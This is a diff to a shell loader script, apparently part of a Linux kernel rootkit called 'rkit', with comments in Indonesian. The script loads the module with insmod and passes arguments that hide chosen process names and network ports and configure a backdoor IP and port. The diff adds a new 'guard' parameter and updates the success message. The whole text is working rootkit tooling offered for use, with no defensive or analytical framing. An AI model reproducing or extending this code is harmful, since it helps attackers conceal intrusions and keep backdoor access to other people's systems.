@@ -18,11 +18,13 @@ fi
 
 names=""
 ports=""
+guards=""
 if [ -f "$STATE" ]; then
 	while read -r kind val _rest; do
 		case "$kind" in
-			name) names="${names:+$names,}$val" ;;
-			port) ports="${ports:+$ports,}$val" ;;
+			name)  names="${names:+$names,}$val" ;;
+			port)  ports="${ports:+$ports,}$val" ;;
+			guard) guards="${guards:+$guards,}$val" ;;
 		esac
 	done < "$STATE"
 fi
@@ -32,6 +34,7 @@ ARGS=""
 # (kedua backend legacy & modern kini punya hideport + backdoor_ip)
 [ -n "$names" ] && ARGS="$ARGS hide=$names"
 [ -n "$ports" ] && ARGS="$ARGS hideport=$ports"
+[ -n "$guards" ] && ARGS="$ARGS guardcomm=$guards"
 if [ -f "$BACKDOOR_CONF" ]; then
 	BIP=$(sed -n 's/^backdoor_ip=//p' "$BACKDOOR_CONF")
 	BPORT=$(sed -n 's/^backdoor_port=//p' "$BACKDOOR_CONF")
@@ -44,7 +47,7 @@ fi
 # word-splitting ARGS disengaja (nilai sudah diformat sendiri, tanpa spasi)
 # shellcheck disable=SC2086
 if insmod "$KO" $ARGS; then
-	echo "rkit-load: OK — $KO (state: ${names:-kosong} nama, ${ports:-kosong} port)"
+	echo "rkit-load: OK — $KO (state: ${names:-kosong} nama, ${ports:-kosong} port, ${guards:-kosong} guard)"
 	exit 0
 fi
 echo "rkit-load: insmod gagal" >&2
